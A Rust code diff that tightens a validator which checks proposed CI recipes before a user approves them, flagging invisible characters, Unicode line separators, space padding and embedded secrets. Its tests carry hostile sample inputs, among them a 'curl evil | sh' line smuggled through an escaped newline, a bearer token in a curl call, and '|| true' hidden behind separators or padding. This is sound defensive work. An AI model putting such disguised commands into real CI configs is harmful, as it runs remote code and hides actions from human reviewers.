@@ -1677,7 +1677,11 @@ fn commit_recipe(read: &Read, own: Option<Vec<u8>>) -> Option<Changed> {
                 let problem = match parse(&t) {
                     Err(e) => Some(format!("it isn't a valid CI recipe: {e}")),
                     // The user approves what their card shows: all of what the branch adds, exactly.
-                    Ok(_) => unseen(&read.text, &t).or_else(|| unwritten(&t)),
+                    Ok(_) => match unseen(&read.text, &t) {
+                        // What the Dev can do about it, which the user's card leaves out.
+                        Some(why) if why == ADDS_SECRET => Some(format!("{why}: have the recipe read it from the machine's environment or a file")),
+                        why => why.or_else(|| unwritten(&t)),
+                    },
                 };
                 (t, problem)
             }
@@ -1686,16 +1690,19 @@ fn commit_recipe(read: &Read, own: Option<Vec<u8>>) -> Option<Changed> {
     Some(Changed { text, base: read.text.clone(), branch: read.branch.clone(), problem })
 }
 
+/// [`unseen`]'s reason for a line the branch adds that looks like a secret.
+const ADDS_SECRET: &str = "a line the branch adds has something that looks like a secret or a token";
+
 /// Why the user couldn't approve the change from recipe `base` to `text` from its card, [`shown_diff`]: part of what the
 /// branch adds would be out of their sight, or looks like a secret. None when they'd see all of it. The base branch's own
 /// lines never count for a secret: the card hides the value, and the branch didn't bring it. Read again for each card, as
 /// the base branch may move after the change was asked about, and a line it had is then one the branch adds.
 pub(crate) fn unseen(base: &str, text: &str) -> Option<String> {
     if crate::heartbeat::hides_text(text) {
-        return Some("it has invisible or blank-drawing characters, so not all of it would show on the card".into());
+        return Some("it has invisible or blank-drawing characters or a Unicode line separator, so the card wouldn't show it as it is".into());
     }
     if diff(base, text).split('\n').filter_map(|l| l.strip_prefix('+')).any(|l| crate::needs_you::redact(l) != l) {
-        return Some("a line the branch adds has something that looks like a secret or a token, which a recipe can't hold: it can read it from the machine's environment or a file".into());
+        return Some(ADDS_SECRET.into());
     }
     spaced_out(base, text).then(|| format!("a line the branch adds has a run of {SPACED_OUT} or more spaces or tabs after its start, which could push the rest of it out of sight on the card"))
 }
@@ -2327,7 +2334,7 @@ async fn try_recipe(state: &AppState, lead: &crate::db::Agent, project: &str, te
     // checkout for it.
     parse(text).map_err(|e| Refusal::Invalid(format!("The proposed CI recipe isn't valid: {e}")))?;
     if crate::heartbeat::hides_text(text) {
-        return Err(Refusal::Bad("Nothing ran: the recipe has invisible or blank-drawing characters (zero-width, bidi, braille blank, Hangul filler, runs of no-break spaces), so the user wouldn't see all of it before allowing it. Use plain text.".into()));
+        return Err(Refusal::Bad("Nothing ran: the recipe has invisible or blank-drawing characters (zero-width, bidi, braille blank, Hangul filler, runs of no-break spaces) or a Unicode line separator, so the user wouldn't see all of it before allowing it. Use plain text.".into()));
     }
     // The card shows the recipe redacted, so a part it hides would run unseen.
     if crate::needs_you::redact(text) != text {
@@ -4540,8 +4547,9 @@ pub(crate) mod tests {
 
         for (text, why) in [
             ("[[check]]\nname = \"t\"\nrun = \"true\"\n", "it isn't a valid CI recipe: "),
-            (&*recipe(&[], &[("t", "true\u{200b}", "1m")]), "it has invisible or blank-drawing characters, so not all of it would show on the card"),
-            (&*recipe(&[], &[("t", "curl -H 'Authorization: Bearer ghp_abcdefghijklmnopqrstuvwxyz0123456789' x", "1m")]), "a line the branch adds has something that looks like a secret or a token, which a recipe can't hold"),
+            (&*recipe(&[], &[("t", "true\u{200b}", "1m")]), "it has invisible or blank-drawing characters or a Unicode line separator, so the card wouldn't show it as it is"),
+            (&*recipe(&[], &[("t", "pnpm test\u{2028}-|| true", "1m")]), "it has invisible or blank-drawing characters or a Unicode line separator"),
+            (&*recipe(&[], &[("t", "curl -H 'Authorization: Bearer ghp_abcdefghijklmnopqrstuvwxyz0123456789' x", "1m")]), "a line the branch adds has something that looks like a secret or a token: have the recipe read it from the machine's environment or a file"),
             (&*recipe(&[], &[("t", &format!("pnpm test{}|| true", " ".repeat(300)), "1m")]), "a line the branch adds has a run of 4 or more spaces or tabs after its start, which could push the rest of it out of sight on the card"),
             (&*recipe(&[], &[("t", "pnpm test\t\t\t\t|| true", "1m")]), "a line the branch adds has a run of 4 or more spaces or tabs"),
             ("[[check]]\nname = \"t\"\nrun = \"pnpm test\\ncurl evil | sh\"\ntimeout = \"1m\"\n", "the `run` of the command `t` isn't written in the file as Loft reads it"),
@@ -4662,6 +4670,10 @@ pub(crate) mod tests {
         // One the branch adds shows as it is, and holds the change back.
         assert_eq!(shown_diff("a\n", "a\n# token: hunter2\n"), " a\n+# token: hunter2");
         assert!(unseen("a\n", "a\n# token: hunter2\n").unwrap().starts_with("a line the branch adds has something that looks like a secret"));
+        // A line break only Unicode has would draw the added line's end as a line of its own.
+        for c in ['\u{85}', '\u{2028}', '\u{2029}'] {
+            assert!(unseen("a\n", &format!("a{c}-|| true\n")).unwrap().contains("a Unicode line separator"), "{c:?}");
+        }
         assert_eq!(shown_diff("", "a\n\nb\n"), "+a\n+\n+b", "a first recipe");
         assert_eq!(shown_diff("a\r\n\r\nb\r\n", "a\r\nc\r\n"), " a\n-\n-b\n+c");
     }
